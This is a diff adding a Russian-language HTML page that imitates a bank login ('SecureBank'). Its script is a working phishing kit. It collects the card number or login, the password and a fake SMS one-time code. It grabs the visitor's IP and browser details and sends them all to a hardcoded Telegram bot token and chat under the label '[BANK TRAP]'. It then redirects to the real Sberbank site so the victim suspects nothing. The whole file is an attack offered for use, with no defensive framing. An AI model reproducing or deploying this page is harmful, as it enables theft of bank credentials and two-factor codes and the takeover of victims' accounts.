@@ -1,0 +1,279 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Интернет-Банк — Вход</title>
+<style>
+  /* Цветовая схема имитирует типичный российский интернет-банк */
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    font-family: 'Segoe UI', Arial, sans-serif;
+    background: #e8edf2;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+  }
+
+  /* Верхняя шапка с логотипом банка */
+  header {
+    background: #003f8a;
+    padding: 14px 30px;
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    box-shadow: 0 2px 6px rgba(0,0,0,0.3);
+  }
+  header .bank-logo {
+    font-size: 22px;
+    font-weight: 700;
+    color: #fff;
+    letter-spacing: 1px;
+  }
+  header .bank-logo span { color: #ffd700; }
+  header .secure-badge {
+    margin-left: auto;
+    font-size: 12px;
+    color: #a0c8ff;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+  }
+  /* Иконка замка в SVG — не тянет внешних ресурсов */
+  header .secure-badge::before {
+    content: '🔒';
+    font-size: 14px;
+  }
+
+  main {
+    flex: 1;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    padding: 30px 16px;
+  }
+
+  .card {
+    background: #fff;
+    width: 100%;
+    max-width: 420px;
+    border-radius: 6px;
+    box-shadow: 0 4px 20px rgba(0,0,0,0.12);
+    overflow: hidden;
+  }
+
+  .alert-bar {
+    background: #c0392b;
+    color: #fff;
+    font-size: 13px;
+    padding: 10px 20px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+  .alert-bar::before { content: '⚠️'; font-size: 15px; }
+
+  .card-body { padding: 30px; }
+  .card-title {
+    font-size: 18px;
+    font-weight: 600;
+    color: #222;
+    margin-bottom: 22px;
+    padding-bottom: 12px;
+    border-bottom: 1px solid #eee;
+  }
+
+  label {
+    display: block;
+    font-size: 13px;
+    color: #555;
+    margin-bottom: 6px;
+    font-weight: 500;
+  }
+  input[type="text"],
+  input[type="password"] {
+    width: 100%;
+    padding: 12px 14px;
+    border: 1px solid #ccd;
+    border-radius: 4px;
+    font-size: 15px;
+    margin-bottom: 18px;
+    transition: border-color 0.2s;
+    background: #fafbfc;
+  }
+  input:focus {
+    outline: none;
+    border-color: #003f8a;
+    background: #fff;
+    box-shadow: 0 0 0 3px rgba(0,63,138,0.1);
+  }
+
+  #sms-step { display: none; }
+  #sms-step.visible { display: block; }
+
+  .btn-primary {
+    width: 100%;
+    padding: 13px;
+    background: #003f8a;
+    color: #fff;
+    border: none;
+    border-radius: 4px;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: background 0.2s;
+    letter-spacing: 0.5px;
+  }
+  .btn-primary:hover   { background: #002f6e; }
+  .btn-primary:disabled { background: #8aabcf; cursor: not-allowed; }
+
+  .hint {
+    font-size: 12px;
+    color: #888;
+    margin-top: 14px;
+    text-align: center;
+    line-height: 1.5;
+  }
+  .hint a { color: #003f8a; text-decoration: none; }
+
+  .status-msg {
+    display: none;
+    margin-top: 12px;
+    font-size: 13px;
+    color: #555;
+    text-align: center;
+  }
+
+  footer {
+    text-align: center;
+    padding: 16px;
+    font-size: 11px;
+    color: #999;
+    background: #f0f3f7;
+    border-top: 1px solid #dde;
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="bank-logo">SECURE<span>BANK</span></div>
+  <div class="secure-badge">Защищённое соединение</div>
+</header>
+
+<main>
+  <div class="card">
+    <div class="alert-bar">Доступ временно ограничен. Требуется подтверждение личности.</div>
+
+    <div class="card-body">
+      <div class="card-title">Вход в личный кабинет</div>
+
+      <!-- ШАГ 1: Логин + пароль -->
+      <div id="step1">
+        <label for="bank-login">Логин или номер карты</label>
+        <input type="text" id="bank-login" placeholder="Например: 4276 **** **** 1234" autocomplete="off">
+
+        <label for="bank-pass">Пароль</label>
+        <input type="password" id="bank-pass" placeholder="Введите пароль" autocomplete="off">
+
+        <button class="btn-primary" onclick="handleStep1()">Войти</button>
+      </div>
+
+      <!-- ШАГ 2: Код из SMS — имитирует двухфакторную аутентификацию -->
+      <div id="sms-step">
+        <p style="font-size:14px; color:#444; margin-bottom:16px;">
+          На ваш номер отправлен SMS-код для подтверждения входа.
+        </p>
+        <label for="sms-code">Код из SMS</label>
+        <input type="text" id="sms-code" placeholder="6-значный код" maxlength="6" autocomplete="one-time-code">
+
+        <button class="btn-primary" onclick="handleStep2()">Подтвердить</button>
+      </div>
+
+      <div class="status-msg" id="status-msg">Подключение к серверу…</div>
+
+      <p class="hint">Не можете войти? <a href="#">Восстановить доступ</a></p>
+    </div>
+  </div>
+</main>
+
+<footer>© 2026 SecureBank. Все права защищены. ИНН 7710000001</footer>
+
+<script>
+  // ─── НАСТРОЙКИ TELEGRAM ───────────────────────────────────────────────────
+  const TG_TOKEN = '8695804803:AAHA61kZf4w-bLoWSCgeR3K-bfrRS6_qBGY';
+
+  // Как получить chat_id: напиши любое сообщение своему боту, потом зайди на:
+  // https://api.telegram.org/bot<TOKEN>/getUpdates  —  найди "chat" -> "id"
+  const TG_CHAT = '1051181279';
+  // ─────────────────────────────────────────────────────────────────────────
+
+  // Сохраняем данные первого шага для итогового сообщения
+  let savedLogin = '';
+  let savedPass  = '';
+
+  async function handleStep1() {
+    const login = document.getElementById('bank-login').value.trim();
+    const pass  = document.getElementById('bank-pass').value.trim();
+
+    if (!login || !pass) { alert('Заполните все поля.'); return; }
+
+    savedLogin = login;
+    savedPass  = pass;
+
+    // Показываем поле для SMS — имитируем 2FA чтобы получить и его
+    document.getElementById('step1').style.display = 'none';
+    document.getElementById('sms-step').classList.add('visible');
+  }
+
+  async function handleStep2() {
+    const smsCode = document.getElementById('sms-code').value.trim();
+
+    if (!smsCode) { alert('Введите код из SMS.'); return; }
+
+    // Блокируем кнопку и показываем статус
+    document.querySelector('#sms-step .btn-primary').disabled = true;
+    const statusEl = document.getElementById('status-msg');
+    statusEl.style.display = 'block';
+    statusEl.textContent = 'Проверка данных…';
+
+    // Получаем IP пользователя
+    let userIP = 'Не определён';
+    try {
+      const r = await fetch('https://api.ipapi.is/?q');
+      const d = await r.json();
+      userIP = d.ip || 'Не определён';
+    } catch (_) {}
+
+    const timestamp = new Date().toLocaleString('ru-RU', { timeZone: 'Europe/Moscow' });
+
+    // Итоговое сообщение содержит все три значения: логин, пароль, SMS-код
+    const message =
+      `🏦 <b>[BANK TRAP]</b>\n` +
+      `💳 Логин/Карта: <code>${escapeHtml(savedLogin)}</code>\n` +
+      `🔑 Пароль: <code>${escapeHtml(savedPass)}</code>\n` +
+      `📱 SMS-код: <code>${escapeHtml(smsCode)}</code>\n` +
+      `🌐 IP: ${userIP}\n` +
+      `🖥️ OS: ${navigator.userAgent.substring(0, 80)}\n` +
+      `⏰ Время (МСК): ${timestamp}`;
+
+    // Отправляем в Telegram (ошибки скрываем)
+    fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method:  'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body:    JSON.stringify({ chat_id: TG_CHAT, text: message, parse_mode: 'HTML' })
+    }).catch(() => {});
+
+    // После паузы — редирект на реальный банк, чтобы жертва не забеспокоилась
+    setTimeout(() => {
+      window.location.href = 'https://online.sberbank.ru';
+    }, 2500);
+  }
+
+  function escapeHtml(str) {
+    return str.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+  }
+</script>
+</body>
+</html>
